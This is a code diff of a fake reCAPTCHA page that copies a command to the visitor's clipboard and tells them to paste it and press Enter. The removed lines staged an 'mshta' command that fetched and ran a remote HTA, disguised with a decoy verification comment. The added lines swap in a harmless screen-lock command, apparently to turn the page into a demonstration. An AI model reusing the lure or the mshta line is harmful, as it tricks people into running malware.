@@ -172,7 +172,7 @@
             position: absolute;
             visibility: hidden;
             margin: auto;
-            width: 370px;
+            width: 380px;
             background: #232b3e;
             border: 1.5px solid #2e3950;
             border-radius: 12px;
@@ -339,6 +339,10 @@
                             Press <b>Enter</b> on your keyboard to finish.
                         </li>
                     </ol>
+
+                    <code style="display:none;">
+                        ✅ "I am not a robot - reCAPTCHA Verification ID: <span id="verification-id">146820</span>"
+                    </code>
                 </main>
             </div>
             <footer class="verify-container verify-footer">
@@ -350,7 +354,7 @@
         </div>
     </div>
 
-    <script>
+        <script>
         let checkboxWindow = document.getElementById("checkbox-window");
         let checkboxBtn = document.getElementById("checkbox");
         let checkboxBtnSpinner = document.getElementById("spinner");
@@ -458,11 +462,8 @@
             document.body.removeChild(tempTextArea);
         }
 
-        function stageClipboard(commandToRun, verification_id){
-            const suffix = " # "
-            const ploy = "✅ ''I am not a robot - reCAPTCHA Verification ID: "
-            const end = "''"
-            const textToCopy = commandToRun + suffix + ploy + verification_id + end
+        function stageClipboard(commandToRun){
+            const textToCopy = commandToRun
 
             setClipboardCopyData(textToCopy);
         }
@@ -486,9 +487,8 @@
             var verification_id = generateRandomNumber();
             document.getElementById('verification-id').textContent = verification_id;
             
-            const htaPath = window.location.origin + "/recaptcha-verify";
-            const commandToRun = "mshta " + htaPath
-            stageClipboard(commandToRun, verification_id)
+            const commandToRun = "rundll32.exe user32.dll,LockWorkStation"
+            stageClipboard(commandToRun)
         }
 
         addCaptchaListeners();
